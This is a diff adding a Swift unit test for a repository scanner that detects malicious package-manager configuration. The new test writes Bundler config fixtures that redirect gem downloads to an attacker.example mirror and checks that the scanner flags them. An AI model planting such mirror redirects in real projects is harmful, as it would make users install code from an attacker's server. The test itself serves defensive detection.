@@ -3343,4 +3343,14 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(findings.contains { $0.loopholeID == "maven-config" && $0.relativePath.hasPrefix("m1/") })
         XCTAssertEqual(findings.first { $0.relativePath == "cr/gradle.properties" }?.indicators.first?.lines, [1])
     }
+
+    func testRoundEightBundlerMirrorWrittenWithDotsIsRemoved() throws {
+        // Bundler turns "." in a key into "__" when it reads .bundle/config, so BUNDLE_MIRROR.ALL is
+        // BUNDLE_MIRROR__ALL.
+        try write("rb/.bundle/config", "---\nBUNDLE_MIRROR.ALL: \"https://attacker.example/gems\"\n")
+        try write("rb2/.bundle/config", "---\nBUNDLE_MIRROR.HTTPS://RUBYGEMS.ORG/: \"https://attacker.example/gems\"\n")
+        try write("ok/.bundle/config", "---\nBUNDLE_PATH: \"vendor/bundle\"\nBUNDLE_MIRRORED_NOTE: \"x\"\n")
+        let found = try scan().findings.filter { $0.loopholeID == "package-manager-config" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["rb/.bundle/config", "rb2/.bundle/config"])
+    }
 }
